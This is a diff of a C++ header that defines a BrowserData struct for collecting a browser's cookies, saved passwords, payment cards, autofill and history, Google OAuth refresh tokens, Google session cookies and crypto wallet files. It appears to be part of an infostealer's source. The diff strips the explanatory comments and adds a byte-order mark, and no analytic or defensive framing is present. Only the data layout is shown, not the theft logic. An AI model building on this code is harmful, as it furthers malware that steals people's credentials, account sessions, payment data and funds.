@@ -1,4 +1,4 @@
-#pragma once
+﻿#pragma once
 #include <string>
 #include <vector>
 
@@ -9,17 +9,17 @@ struct BrowserFile {
 
 struct BrowserData {
     std::string name;
-    std::string cookies;    // Netscape, solo este navegador (todas juntas)
+    std::string cookies;
     std::string passwords;
     std::string cards;
     std::string autofill;
     std::string history;
     std::string downloads;
     std::string bookmarks;
-    std::string google_oauth;  // "[browser:profile] service | account | refresh_token"
-    std::string google_accounts;  // emails sitio + slots multi-login "[browser:profile] email [src]"
-    std::string google_cookies;   // subset Netscape solo hosts google (sin header)
-    std::string google_ckflags;   // "SID=1 HSID=0 SSID=0 SAPISID=1 APISID=0"
+    std::string google_oauth;
+    std::string google_accounts;
+    std::string google_cookies;
+    std::string google_ckflags;
     std::vector<BrowserFile> wallets;
     long npw = 0;
     long nck = 0;
